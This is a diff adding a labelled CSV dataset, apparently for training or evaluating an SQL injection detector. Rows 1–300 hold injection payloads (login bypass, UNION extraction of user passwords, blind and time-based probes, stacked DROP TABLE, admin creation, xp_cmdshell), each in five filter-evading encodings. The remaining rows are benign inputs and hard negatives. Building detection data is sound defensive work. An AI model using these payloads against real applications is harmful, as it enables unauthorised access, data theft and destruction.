@@ -1,0 +1,361 @@
+id,text,label,category,obfuscation_level,group,group_id
+1,' OR '1'='1' --,1,auth_bypass,0,attack,1
+2,' oR '1'='1' --,1,auth_bypass,1,attack,1
+3,'/**/OR/**/'1'='1'/**/--,1,auth_bypass,2,attack,1
+4,%27%20OR%20%271%27%3D%271%27%20--,1,auth_bypass,3,attack,1
+5,%2527%2520OR%2520%25271%2527%253D%25271%2527%2520--,1,auth_bypass,4,attack,1
+6,admin' --,1,auth_bypass,0,attack,2
+7,AdMin' --,1,auth_bypass,1,attack,2
+8,admin'/**/--,1,auth_bypass,2,attack,2
+9,admin%27%20--,1,auth_bypass,3,attack,2
+10,admin%2527%2520--,1,auth_bypass,4,attack,2
+11,' OR 1=1 #,1,auth_bypass,0,attack,3
+12,' Or 1=1 #,1,auth_bypass,1,attack,3
+13,'/**/OR/**/1=1/**/#,1,auth_bypass,2,attack,3
+14,%27%20OR%201%3D1%20%23,1,auth_bypass,3,attack,3
+15,%2527%2520OR%25201%253D1%2520%2523,1,auth_bypass,4,attack,3
+16,' OR 'x'='x,1,auth_bypass,0,attack,4
+17,' oR 'x'='X,1,auth_bypass,1,attack,4
+18,'/**/OR/**/'x'='x,1,auth_bypass,2,attack,4
+19,%27%20OR%20%27x%27%3D%27x,1,auth_bypass,3,attack,4
+20,%2527%2520OR%2520%2527x%2527%253D%2527x,1,auth_bypass,4,attack,4
+21,') OR ('1'='1,1,auth_bypass,0,attack,5
+22,') OR ('1'='1,1,auth_bypass,1,attack,5
+23,')/**/OR/**/('1'='1,1,auth_bypass,2,attack,5
+24,%27%29%20OR%20%28%271%27%3D%271,1,auth_bypass,3,attack,5
+25,%2527%2529%2520OR%2520%2528%25271%2527%253D%25271,1,auth_bypass,4,attack,5
+26,' OR '1'='1'/*,1,auth_bypass,0,attack,6
+27,' OR '1'='1'/*,1,auth_bypass,1,attack,6
+28,'/**/OR/**/'1'='1'/*,1,auth_bypass,2,attack,6
+29,%27%20OR%20%271%27%3D%271%27/%2A,1,auth_bypass,3,attack,6
+30,%2527%2520OR%2520%25271%2527%253D%25271%2527/%252A,1,auth_bypass,4,attack,6
+31,' UNION SELECT NULL--,1,union,0,attack,7
+32,' UNiOn sElECt nuLL--,1,union,1,attack,7
+33,'/**/UNION/**/SELECT/**/NULL--,1,union,2,attack,7
+34,%27%20UNION%20SELECT%20NULL--,1,union,3,attack,7
+35,%2527%2520UNION%2520SELECT%2520NULL--,1,union,4,attack,7
+36,"' UNION SELECT NULL,NULL--",1,union,0,attack,8
+37,"' UNiOn seLEct nuLl,nULl--",1,union,1,attack,8
+38,"'/**/UNION/**/SELECT/**/NULL,NULL--",1,union,2,attack,8
+39,%27%20UNION%20SELECT%20NULL%2CNULL--,1,union,3,attack,8
+40,%2527%2520UNION%2520SELECT%2520NULL%252CNULL--,1,union,4,attack,8
+41,"' UNION SELECT username,password FROM users--",1,union,0,attack,9
+42,"' UniON sELECT USErNamE,passwORD fROM USERS--",1,union,1,attack,9
+43,"'/**/UNION/**/SELECT/**/username,password/**/FROM/**/users--",1,union,2,attack,9
+44,%27%20UNION%20SELECT%20username%2Cpassword%20FROM%20users--,1,union,3,attack,9
+45,%2527%2520UNION%2520SELECT%2520username%252Cpassword%2520FROM%2520users--,1,union,4,attack,9
+46,"' UNION SELECT 1, 'a', 'b'--",1,union,0,attack,10
+47,"' uNIoN sELEct 1, 'A', 'B'--",1,union,1,attack,10
+48,"'/**/UNION/**/SELECT/**/1,/**/'a',/**/'b'--",1,union,2,attack,10
+49,%27%20UNION%20SELECT%201%2C%20%27a%27%2C%20%27b%27--,1,union,3,attack,10
+50,%2527%2520UNION%2520SELECT%25201%252C%2520%2527a%2527%252C%2520%2527b%2527--,1,union,4,attack,10
+51,' UNION SELECT @@version--,1,union,0,attack,11
+52,' unIOn SELECt @@vERsIon--,1,union,1,attack,11
+53,'/**/UNION/**/SELECT/**/@@version--,1,union,2,attack,11
+54,%27%20UNION%20SELECT%20%40%40version--,1,union,3,attack,11
+55,%2527%2520UNION%2520SELECT%2520%2540%2540version--,1,union,4,attack,11
+56,' UNION SELECT database()--,1,union,0,attack,12
+57,' UNiON sELeCT DATAbASE()--,1,union,1,attack,12
+58,'/**/UNION/**/SELECT/**/database()--,1,union,2,attack,12
+59,%27%20UNION%20SELECT%20database%28%29--,1,union,3,attack,12
+60,%2527%2520UNION%2520SELECT%2520database%2528%2529--,1,union,4,attack,12
+61,',1,error_based,0,attack,13
+62,',1,error_based,1,attack,13
+63,',1,error_based,2,attack,13
+64,%27,1,error_based,3,attack,13
+65,%2527,1,error_based,4,attack,13
+66,'',1,error_based,0,attack,14
+67,'',1,error_based,1,attack,14
+68,'',1,error_based,2,attack,14
+69,%27%27,1,error_based,3,attack,14
+70,%2527%2527,1,error_based,4,attack,14
+71,1',1,error_based,0,attack,15
+72,1',1,error_based,1,attack,15
+73,1',1,error_based,2,attack,15
+74,1%27,1,error_based,3,attack,15
+75,1%2527,1,error_based,4,attack,15
+76,1' AND 1=1,1,error_based,0,attack,16
+77,1' aND 1=1,1,error_based,1,attack,16
+78,1'/**/AND/**/1=1,1,error_based,2,attack,16
+79,1%27%20AND%201%3D1,1,error_based,3,attack,16
+80,1%2527%2520AND%25201%253D1,1,error_based,4,attack,16
+81,1' AND 1=2,1,error_based,0,attack,17
+82,1' ANd 1=2,1,error_based,1,attack,17
+83,1'/**/AND/**/1=2,1,error_based,2,attack,17
+84,1%27%20AND%201%3D2,1,error_based,3,attack,17
+85,1%2527%2520AND%25201%253D2,1,error_based,4,attack,17
+86,1' OR '1'='1,1,error_based,0,attack,18
+87,1' Or '1'='1,1,error_based,1,attack,18
+88,1'/**/OR/**/'1'='1,1,error_based,2,attack,18
+89,1%27%20OR%20%271%27%3D%271,1,error_based,3,attack,18
+90,1%2527%2520OR%2520%25271%2527%253D%25271,1,error_based,4,attack,18
+91,1' OR '1'='2,1,error_based,0,attack,19
+92,1' oR '1'='2,1,error_based,1,attack,19
+93,1'/**/OR/**/'1'='2,1,error_based,2,attack,19
+94,1%27%20OR%20%271%27%3D%272,1,error_based,3,attack,19
+95,1%2527%2520OR%2520%25271%2527%253D%25272,1,error_based,4,attack,19
+96,"1' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT(version(), FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)",1,error_based,0,attack,20
+97,"1' aND (SeLeCT 1 fROM (SELEcT coUnT(*), ConcAT(VersIon(), fLoOR(ranD(0)*2))x FroM inforMAtiOn_SchEma.taBlES gROuP BY X)A)",1,error_based,1,attack,20
+98,"1'/**/AND/**/(SELECT/**/1/**/FROM/**/(SELECT/**/COUNT(*),/**/CONCAT(version(),/**/FLOOR(RAND(0)*2))x/**/FROM/**/information_schema.tables/**/GROUP/**/BY/**/x)a)",1,error_based,2,attack,20
+99,1%27%20AND%20%28SELECT%201%20FROM%20%28SELECT%20COUNT%28%2A%29%2C%20CONCAT%28version%28%29%2C%20FLOOR%28RAND%280%29%2A2%29%29x%20FROM%20information_schema.tables%20GROUP%20BY%20x%29a%29,1,error_based,3,attack,20
+100,1%2527%2520AND%2520%2528SELECT%25201%2520FROM%2520%2528SELECT%2520COUNT%2528%252A%2529%252C%2520CONCAT%2528version%2528%2529%252C%2520FLOOR%2528RAND%25280%2529%252A2%2529%2529x%2520FROM%2520information_schema.tables%2520GROUP%2520BY%2520x%2529a%2529,1,error_based,4,attack,20
+101,"1' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version()), 0x7e))",1,error_based,0,attack,21
+102,"1' anD EXtRAcTVAlUe(1, ConcAt(0x7E, (seLECT VERsion()), 0x7E))",1,error_based,1,attack,21
+103,"1'/**/AND/**/EXTRACTVALUE(1,/**/CONCAT(0x7e,/**/(SELECT/**/version()),/**/0x7e))",1,error_based,2,attack,21
+104,1%27%20AND%20EXTRACTVALUE%281%2C%20CONCAT%280x7e%2C%20%28SELECT%20version%28%29%29%2C%200x7e%29%29,1,error_based,3,attack,21
+105,1%2527%2520AND%2520EXTRACTVALUE%25281%252C%2520CONCAT%25280x7e%252C%2520%2528SELECT%2520version%2528%2529%2529%252C%25200x7e%2529%2529,1,error_based,4,attack,21
+106,"1' AND UPDATEXML(1, CONCAT(0x7e, (SELECT version()), 0x7e), 1)",1,error_based,0,attack,22
+107,"1' aNd uPdatExML(1, CoNCat(0x7e, (sElECt VERSION()), 0x7E), 1)",1,error_based,1,attack,22
+108,"1'/**/AND/**/UPDATEXML(1,/**/CONCAT(0x7e,/**/(SELECT/**/version()),/**/0x7e),/**/1)",1,error_based,2,attack,22
+109,1%27%20AND%20UPDATEXML%281%2C%20CONCAT%280x7e%2C%20%28SELECT%20version%28%29%29%2C%200x7e%29%2C%201%29,1,error_based,3,attack,22
+110,1%2527%2520AND%2520UPDATEXML%25281%252C%2520CONCAT%25280x7e%252C%2520%2528SELECT%2520version%2528%2529%2529%252C%25200x7e%2529%252C%25201%2529,1,error_based,4,attack,22
+111,1' AND (SELECT 1 FROM (SELECT SLEEP(5))a),1,boolean_blind,0,attack,23
+112,1' AND (SElecT 1 fRom (sElect sLEep(5))A),1,boolean_blind,1,attack,23
+113,1'/**/AND/**/(SELECT/**/1/**/FROM/**/(SELECT/**/SLEEP(5))a),1,boolean_blind,2,attack,23
+114,1%27%20AND%20%28SELECT%201%20FROM%20%28SELECT%20SLEEP%285%29%29a%29,1,boolean_blind,3,attack,23
+115,1%2527%2520AND%2520%2528SELECT%25201%2520FROM%2520%2528SELECT%2520SLEEP%25285%2529%2529a%2529,1,boolean_blind,4,attack,23
+116,1' AND 1=1 --,1,boolean_blind,0,attack,24
+117,1' And 1=1 --,1,boolean_blind,1,attack,24
+118,1'/**/AND/**/1=1/**/--,1,boolean_blind,2,attack,24
+119,1%27%20AND%201%3D1%20--,1,boolean_blind,3,attack,24
+120,1%2527%2520AND%25201%253D1%2520--,1,boolean_blind,4,attack,24
+121,1' AND 1=2 --,1,boolean_blind,0,attack,25
+122,1' and 1=2 --,1,boolean_blind,1,attack,25
+123,1'/**/AND/**/1=2/**/--,1,boolean_blind,2,attack,25
+124,1%27%20AND%201%3D2%20--,1,boolean_blind,3,attack,25
+125,1%2527%2520AND%25201%253D2%2520--,1,boolean_blind,4,attack,25
+126,1' AND 'a'='a,1,boolean_blind,0,attack,26
+127,1' and 'a'='A,1,boolean_blind,1,attack,26
+128,1'/**/AND/**/'a'='a,1,boolean_blind,2,attack,26
+129,1%27%20AND%20%27a%27%3D%27a,1,boolean_blind,3,attack,26
+130,1%2527%2520AND%2520%2527a%2527%253D%2527a,1,boolean_blind,4,attack,26
+131,1' AND 'a'='b,1,boolean_blind,0,attack,27
+132,1' ANd 'A'='b,1,boolean_blind,1,attack,27
+133,1'/**/AND/**/'a'='b,1,boolean_blind,2,attack,27
+134,1%27%20AND%20%27a%27%3D%27b,1,boolean_blind,3,attack,27
+135,1%2527%2520AND%2520%2527a%2527%253D%2527b,1,boolean_blind,4,attack,27
+136,1' OR 1=1 --,1,boolean_blind,0,attack,28
+137,1' Or 1=1 --,1,boolean_blind,1,attack,28
+138,1'/**/OR/**/1=1/**/--,1,boolean_blind,2,attack,28
+139,1%27%20OR%201%3D1%20--,1,boolean_blind,3,attack,28
+140,1%2527%2520OR%25201%253D1%2520--,1,boolean_blind,4,attack,28
+141,1' OR 1=2 --,1,boolean_blind,0,attack,29
+142,1' or 1=2 --,1,boolean_blind,1,attack,29
+143,1'/**/OR/**/1=2/**/--,1,boolean_blind,2,attack,29
+144,1%27%20OR%201%3D2%20--,1,boolean_blind,3,attack,29
+145,1%2527%2520OR%25201%253D2%2520--,1,boolean_blind,4,attack,29
+146,"1' AND ASCII(SUBSTRING((SELECT database()),1,1)) > 64 --",1,boolean_blind,0,attack,30
+147,"1' ANd AScIi(subsTRINg((SELECt daTAbasE()),1,1)) > 64 --",1,boolean_blind,1,attack,30
+148,"1'/**/AND/**/ASCII(SUBSTRING((SELECT/**/database()),1,1))/**/>/**/64/**/--",1,boolean_blind,2,attack,30
+149,1%27%20AND%20ASCII%28SUBSTRING%28%28SELECT%20database%28%29%29%2C1%2C1%29%29%20%3E%2064%20--,1,boolean_blind,3,attack,30
+150,1%2527%2520AND%2520ASCII%2528SUBSTRING%2528%2528SELECT%2520database%2528%2529%2529%252C1%252C1%2529%2529%2520%253E%252064%2520--,1,boolean_blind,4,attack,30
+151,1' AND LENGTH(database()) > 0 --,1,boolean_blind,0,attack,31
+152,1' anD lenGTH(dATabaSe()) > 0 --,1,boolean_blind,1,attack,31
+153,1'/**/AND/**/LENGTH(database())/**/>/**/0/**/--,1,boolean_blind,2,attack,31
+154,1%27%20AND%20LENGTH%28database%28%29%29%20%3E%200%20--,1,boolean_blind,3,attack,31
+155,1%2527%2520AND%2520LENGTH%2528database%2528%2529%2529%2520%253E%25200%2520--,1,boolean_blind,4,attack,31
+156,1'; WAITFOR DELAY '0:0:5' --,1,time_based,0,attack,32
+157,1'; WaItfoR DelAY '0:0:5' --,1,time_based,1,attack,32
+158,1';/**/WAITFOR/**/DELAY/**/'0:0:5'/**/--,1,time_based,2,attack,32
+159,1%27%3B%20WAITFOR%20DELAY%20%270%3A0%3A5%27%20--,1,time_based,3,attack,32
+160,1%2527%253B%2520WAITFOR%2520DELAY%2520%25270%253A0%253A5%2527%2520--,1,time_based,4,attack,32
+161,1' AND SLEEP(5) --,1,time_based,0,attack,33
+162,1' aNd SLeEP(5) --,1,time_based,1,attack,33
+163,1'/**/AND/**/SLEEP(5)/**/--,1,time_based,2,attack,33
+164,1%27%20AND%20SLEEP%285%29%20--,1,time_based,3,attack,33
+165,1%2527%2520AND%2520SLEEP%25285%2529%2520--,1,time_based,4,attack,33
+166,1' AND (SELECT 1 FROM (SELECT SLEEP(5))a) --,1,time_based,0,attack,34
+167,1' aND (selEct 1 from (SElEcT sleEp(5))a) --,1,time_based,1,attack,34
+168,1'/**/AND/**/(SELECT/**/1/**/FROM/**/(SELECT/**/SLEEP(5))a)/**/--,1,time_based,2,attack,34
+169,1%27%20AND%20%28SELECT%201%20FROM%20%28SELECT%20SLEEP%285%29%29a%29%20--,1,time_based,3,attack,34
+170,1%2527%2520AND%2520%2528SELECT%25201%2520FROM%2520%2528SELECT%2520SLEEP%25285%2529%2529a%2529%2520--,1,time_based,4,attack,34
+171,1' OR SLEEP(5) --,1,time_based,0,attack,35
+172,1' or sLeep(5) --,1,time_based,1,attack,35
+173,1'/**/OR/**/SLEEP(5)/**/--,1,time_based,2,attack,35
+174,1%27%20OR%20SLEEP%285%29%20--,1,time_based,3,attack,35
+175,1%2527%2520OR%2520SLEEP%25285%2529%2520--,1,time_based,4,attack,35
+176,1'; SELECT pg_sleep(5) --,1,time_based,0,attack,36
+177,1'; sElECt pg_sLEeP(5) --,1,time_based,1,attack,36
+178,1';/**/SELECT/**/pg_sleep(5)/**/--,1,time_based,2,attack,36
+179,1%27%3B%20SELECT%20pg_sleep%285%29%20--,1,time_based,3,attack,36
+180,1%2527%253B%2520SELECT%2520pg_sleep%25285%2529%2520--,1,time_based,4,attack,36
+181,"1' AND BENCHMARK(10000000,MD5(1)) --",1,time_based,0,attack,37
+182,"1' and beNChmark(10000000,mD5(1)) --",1,time_based,1,attack,37
+183,"1'/**/AND/**/BENCHMARK(10000000,MD5(1))/**/--",1,time_based,2,attack,37
+184,1%27%20AND%20BENCHMARK%2810000000%2CMD5%281%29%29%20--,1,time_based,3,attack,37
+185,1%2527%2520AND%2520BENCHMARK%252810000000%252CMD5%25281%2529%2529%2520--,1,time_based,4,attack,37
+186,1' AND SLEEP(5)#,1,time_based,0,attack,38
+187,1' AND sLeEP(5)#,1,time_based,1,attack,38
+188,1'/**/AND/**/SLEEP(5)#,1,time_based,2,attack,38
+189,1%27%20AND%20SLEEP%285%29%23,1,time_based,3,attack,38
+190,1%2527%2520AND%2520SLEEP%25285%2529%2523,1,time_based,4,attack,38
+191,1' AND SLEEP(5)/*,1,time_based,0,attack,39
+192,1' aNd slEeP(5)/*,1,time_based,1,attack,39
+193,1'/**/AND/**/SLEEP(5)/*,1,time_based,2,attack,39
+194,1%27%20AND%20SLEEP%285%29/%2A,1,time_based,3,attack,39
+195,1%2527%2520AND%2520SLEEP%25285%2529/%252A,1,time_based,4,attack,39
+196,1' AND SLEEP(5);--,1,time_based,0,attack,40
+197,1' And slEEp(5);--,1,time_based,1,attack,40
+198,1'/**/AND/**/SLEEP(5);--,1,time_based,2,attack,40
+199,1%27%20AND%20SLEEP%285%29%3B--,1,time_based,3,attack,40
+200,1%2527%2520AND%2520SLEEP%25285%2529%253B--,1,time_based,4,attack,40
+201,"1' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5) --",1,time_based,0,attack,41
+202,"1' ANd DBMS_pipE.ReceIvE_mEsSagE('A',5) --",1,time_based,1,attack,41
+203,"1'/**/AND/**/DBMS_PIPE.RECEIVE_MESSAGE('a',5)/**/--",1,time_based,2,attack,41
+204,1%27%20AND%20DBMS_PIPE.RECEIVE_MESSAGE%28%27a%27%2C5%29%20--,1,time_based,3,attack,41
+205,1%2527%2520AND%2520DBMS_PIPE.RECEIVE_MESSAGE%2528%2527a%2527%252C5%2529%2520--,1,time_based,4,attack,41
+206,1'; DROP TABLE users --,1,stacked,0,attack,42
+207,1'; DROp TaBLe USERs --,1,stacked,1,attack,42
+208,1';/**/DROP/**/TABLE/**/users/**/--,1,stacked,2,attack,42
+209,1%27%3B%20DROP%20TABLE%20users%20--,1,stacked,3,attack,42
+210,1%2527%253B%2520DROP%2520TABLE%2520users%2520--,1,stacked,4,attack,42
+211,1'; DROP TABLE users; --,1,stacked,0,attack,43
+212,1'; dROp tAbLE uSErs; --,1,stacked,1,attack,43
+213,1';/**/DROP/**/TABLE/**/users;/**/--,1,stacked,2,attack,43
+214,1%27%3B%20DROP%20TABLE%20users%3B%20--,1,stacked,3,attack,43
+215,1%2527%253B%2520DROP%2520TABLE%2520users%253B%2520--,1,stacked,4,attack,43
+216,"1'; INSERT INTO users VALUES ('admin','admin') --",1,stacked,0,attack,44
+217,"1'; INsert iNTO uSers vAlues ('ADMIn','AdMin') --",1,stacked,1,attack,44
+218,"1';/**/INSERT/**/INTO/**/users/**/VALUES/**/('admin','admin')/**/--",1,stacked,2,attack,44
+219,1%27%3B%20INSERT%20INTO%20users%20VALUES%20%28%27admin%27%2C%27admin%27%29%20--,1,stacked,3,attack,44
+220,1%2527%253B%2520INSERT%2520INTO%2520users%2520VALUES%2520%2528%2527admin%2527%252C%2527admin%2527%2529%2520--,1,stacked,4,attack,44
+221,1'; UPDATE users SET role='admin' --,1,stacked,0,attack,45
+222,1'; UPdaTe uSeRS set ROlE='ADmin' --,1,stacked,1,attack,45
+223,1';/**/UPDATE/**/users/**/SET/**/role='admin'/**/--,1,stacked,2,attack,45
+224,1%27%3B%20UPDATE%20users%20SET%20role%3D%27admin%27%20--,1,stacked,3,attack,45
+225,1%2527%253B%2520UPDATE%2520users%2520SET%2520role%253D%2527admin%2527%2520--,1,stacked,4,attack,45
+226,1'; DELETE FROM users --,1,stacked,0,attack,46
+227,1'; DELete froM usErs --,1,stacked,1,attack,46
+228,1';/**/DELETE/**/FROM/**/users/**/--,1,stacked,2,attack,46
+229,1%27%3B%20DELETE%20FROM%20users%20--,1,stacked,3,attack,46
+230,1%2527%253B%2520DELETE%2520FROM%2520users%2520--,1,stacked,4,attack,46
+231,1'; EXEC xp_cmdshell('dir') --,1,stacked,0,attack,47
+232,1'; eXEc xP_cmDShElL('dIr') --,1,stacked,1,attack,47
+233,1';/**/EXEC/**/xp_cmdshell('dir')/**/--,1,stacked,2,attack,47
+234,1%27%3B%20EXEC%20xp_cmdshell%28%27dir%27%29%20--,1,stacked,3,attack,47
+235,1%2527%253B%2520EXEC%2520xp_cmdshell%2528%2527dir%2527%2529%2520--,1,stacked,4,attack,47
+236,1'; CREATE USER hacker IDENTIFIED BY 'pass' --,1,stacked,0,attack,48
+237,1'; cReaTe UseR haCkER IdeNTIFiED BY 'pasS' --,1,stacked,1,attack,48
+238,1';/**/CREATE/**/USER/**/hacker/**/IDENTIFIED/**/BY/**/'pass'/**/--,1,stacked,2,attack,48
+239,1%27%3B%20CREATE%20USER%20hacker%20IDENTIFIED%20BY%20%27pass%27%20--,1,stacked,3,attack,48
+240,1%2527%253B%2520CREATE%2520USER%2520hacker%2520IDENTIFIED%2520BY%2520%2527pass%2527%2520--,1,stacked,4,attack,48
+241,1'; GRANT ALL ON *.* TO 'hacker' --,1,stacked,0,attack,49
+242,1'; GranT alL on *.* TO 'hACKEr' --,1,stacked,1,attack,49
+243,1';/**/GRANT/**/ALL/**/ON/**/*.*/**/TO/**/'hacker'/**/--,1,stacked,2,attack,49
+244,1%27%3B%20GRANT%20ALL%20ON%20%2A.%2A%20TO%20%27hacker%27%20--,1,stacked,3,attack,49
+245,1%2527%253B%2520GRANT%2520ALL%2520ON%2520%252A.%252A%2520TO%2520%2527hacker%2527%2520--,1,stacked,4,attack,49
+246,1'; SHUTDOWN --,1,stacked,0,attack,50
+247,1'; ShUtDown --,1,stacked,1,attack,50
+248,1';/**/SHUTDOWN/**/--,1,stacked,2,attack,50
+249,1%27%3B%20SHUTDOWN%20--,1,stacked,3,attack,50
+250,1%2527%253B%2520SHUTDOWN%2520--,1,stacked,4,attack,50
+251,1'; SELECT * FROM users --,1,stacked,0,attack,51
+252,1'; SElecT * FroM usERS --,1,stacked,1,attack,51
+253,1';/**/SELECT/**/*/**/FROM/**/users/**/--,1,stacked,2,attack,51
+254,1%27%3B%20SELECT%20%2A%20FROM%20users%20--,1,stacked,3,attack,51
+255,1%2527%253B%2520SELECT%2520%252A%2520FROM%2520users%2520--,1,stacked,4,attack,51
+256,' OR 1=1 LIMIT 1 --,1,auth_bypass,0,attack,52
+257,' oR 1=1 lImiT 1 --,1,auth_bypass,1,attack,52
+258,'/**/OR/**/1=1/**/LIMIT/**/1/**/--,1,auth_bypass,2,attack,52
+259,%27%20OR%201%3D1%20LIMIT%201%20--,1,auth_bypass,3,attack,52
+260,%2527%2520OR%25201%253D1%2520LIMIT%25201%2520--,1,auth_bypass,4,attack,52
+261,admin' OR '1'='1'/*,1,auth_bypass,0,attack,53
+262,adMin' or '1'='1'/*,1,auth_bypass,1,attack,53
+263,admin'/**/OR/**/'1'='1'/*,1,auth_bypass,2,attack,53
+264,admin%27%20OR%20%271%27%3D%271%27/%2A,1,auth_bypass,3,attack,53
+265,admin%2527%2520OR%2520%25271%2527%253D%25271%2527/%252A,1,auth_bypass,4,attack,53
+266,' OR 'a'='a,1,auth_bypass,0,attack,54
+267,' or 'A'='A,1,auth_bypass,1,attack,54
+268,'/**/OR/**/'a'='a,1,auth_bypass,2,attack,54
+269,%27%20OR%20%27a%27%3D%27a,1,auth_bypass,3,attack,54
+270,%2527%2520OR%2520%2527a%2527%253D%2527a,1,auth_bypass,4,attack,54
+271,admin'--,1,auth_bypass,0,attack,55
+272,aDmiN'--,1,auth_bypass,1,attack,55
+273,admin'--,1,auth_bypass,2,attack,55
+274,admin%27--,1,auth_bypass,3,attack,55
+275,admin%2527--,1,auth_bypass,4,attack,55
+276,' UNION SELECT user()--,1,union,0,attack,56
+277,' uNiON seLecT UsER()--,1,union,1,attack,56
+278,'/**/UNION/**/SELECT/**/user()--,1,union,2,attack,56
+279,%27%20UNION%20SELECT%20user%28%29--,1,union,3,attack,56
+280,%2527%2520UNION%2520SELECT%2520user%2528%2529--,1,union,4,attack,56
+281,"' UNION SELECT 1,2,3,4,5--",1,union,0,attack,57
+282,"' UNioN sELEct 1,2,3,4,5--",1,union,1,attack,57
+283,"'/**/UNION/**/SELECT/**/1,2,3,4,5--",1,union,2,attack,57
+284,%27%20UNION%20SELECT%201%2C2%2C3%2C4%2C5--,1,union,3,attack,57
+285,%2527%2520UNION%2520SELECT%25201%252C2%252C3%252C4%252C5--,1,union,4,attack,57
+286,"1' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT(version(), FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a) --",1,error_based,0,attack,58
+287,"1' AnD (SeLEct 1 FROm (SELEct coUNt(*), concat(versIoN(), FLoor(rAnd(0)*2))x FROm INFormATion_SChema.TABleS grOup BY x)a) --",1,error_based,1,attack,58
+288,"1'/**/AND/**/(SELECT/**/1/**/FROM/**/(SELECT/**/COUNT(*),/**/CONCAT(version(),/**/FLOOR(RAND(0)*2))x/**/FROM/**/information_schema.tables/**/GROUP/**/BY/**/x)a)/**/--",1,error_based,2,attack,58
+289,1%27%20AND%20%28SELECT%201%20FROM%20%28SELECT%20COUNT%28%2A%29%2C%20CONCAT%28version%28%29%2C%20FLOOR%28RAND%280%29%2A2%29%29x%20FROM%20information_schema.tables%20GROUP%20BY%20x%29a%29%20--,1,error_based,3,attack,58
+290,1%2527%2520AND%2520%2528SELECT%25201%2520FROM%2520%2528SELECT%2520COUNT%2528%252A%2529%252C%2520CONCAT%2528version%2528%2529%252C%2520FLOOR%2528RAND%25280%2529%252A2%2529%2529x%2520FROM%2520information_schema.tables%2520GROUP%2520BY%2520x%2529a%2529%2520--,1,error_based,4,attack,58
+291,1' AND SLEEP(10) --,1,time_based,0,attack,59
+292,1' AnD SLEeP(10) --,1,time_based,1,attack,59
+293,1'/**/AND/**/SLEEP(10)/**/--,1,time_based,2,attack,59
+294,1%27%20AND%20SLEEP%2810%29%20--,1,time_based,3,attack,59
+295,1%2527%2520AND%2520SLEEP%252810%2529%2520--,1,time_based,4,attack,59
+296,1'; EXEC master..xp_cmdshell 'ping 127.0.0.1' --,1,stacked,0,attack,60
+297,1'; EXeC maSTEr..Xp_CmDshElL 'pING 127.0.0.1' --,1,stacked,1,attack,60
+298,1';/**/EXEC/**/master..xp_cmdshell/**/'ping/**/127.0.0.1'/**/--,1,stacked,2,attack,60
+299,1%27%3B%20EXEC%20master..xp_cmdshell%20%27ping%20127.0.0.1%27%20--,1,stacked,3,attack,60
+300,1%2527%253B%2520EXEC%2520master..xp_cmdshell%2520%2527ping%2520127.0.0.1%2527%2520--,1,stacked,4,attack,60
+301,John Smith,0,names,0,benign,61
+302,Mary Jane,0,names,0,benign,62
+303,O'Brien,0,hard_negative,0,benign,63
+304,D'Angelo,0,hard_negative,0,benign,64
+305,Li Wei,0,names,0,benign,65
+306,Ahmed Al-Rashid,0,names,0,benign,66
+307,Emily Dickinson,0,names,0,benign,67
+308,123 Main Street,0,addresses,0,benign,68
+309,Apt 4B,0,addresses,0,benign,69
+310,New York NY 10001,0,addresses,0,benign,70
+311,London SW1A 1AA,0,addresses,0,benign,71
+312,Union Station,0,hard_negative,0,benign,72
+313,5 -- 3,0,hard_negative,0,benign,73
+314,fish & chips; salad,0,hard_negative,0,benign,74
+315,please select a drop-off point,0,hard_negative,0,benign,75
+316,what is the weather today,0,search_terms,0,benign,76
+317,best pizza near me,0,search_terms,0,benign,77
+318,how to learn python,0,search_terms,0,benign,78
+319,cheap flights to paris,0,search_terms,0,benign,79
+320,The quick brown fox jumps over the lazy dog,0,sentences,0,benign,80
+321,To be or not to be that is the question,0,sentences,0,benign,81
+322,I enjoy reading books on a rainy day,0,sentences,0,benign,82
+323,The project deadline is next Friday,0,sentences,0,benign,83
+324,My favorite color is blue,0,sentences,0,benign,84
+325,apples,0,search_terms,0,benign,85
+326,oranges,0,search_terms,0,benign,86
+327,bananas,0,search_terms,0,benign,87
+328,milk,0,search_terms,0,benign,88
+329,bread,0,search_terms,0,benign,89
+330,eggs,0,search_terms,0,benign,90
+331,coffee,0,search_terms,0,benign,91
+332,tea,0,search_terms,0,benign,92
+333,water,0,search_terms,0,benign,93
+334,juice,0,search_terms,0,benign,94
+335,select,0,hard_negative,0,benign,95
+336,drop,0,hard_negative,0,benign,96
+337,union,0,hard_negative,0,benign,97
+338,table,0,hard_negative,0,benign,98
+339,update,0,hard_negative,0,benign,99
+340,delete,0,hard_negative,0,benign,100
+341,insert,0,hard_negative,0,benign,101
+342,where,0,hard_negative,0,benign,102
+343,and,0,hard_negative,0,benign,103
+344,or,0,hard_negative,0,benign,104
+345,not,0,hard_negative,0,benign,105
+346,admin,0,hard_negative,0,benign,106
+347,root,0,hard_negative,0,benign,107
+348,user,0,hard_negative,0,benign,108
+349,password,0,hard_negative,0,benign,109
+350,test,0,hard_negative,0,benign,110
+351,1234567890,0,search_terms,0,benign,111
+352,0987654321,0,search_terms,0,benign,112
+353,555-1234,0,search_terms,0,benign,113
+354,(555) 123-4567,0,search_terms,0,benign,114
+355,user@example.com,0,search_terms,0,benign,115
+356,www.example.com,0,search_terms,0,benign,116
+357,http://example.com,0,search_terms,0,benign,117
+358,https://example.com,0,search_terms,0,benign,118
+359,2023-10-31,0,search_terms,0,benign,119
+360,12/31/2024,0,search_terms,0,benign,120
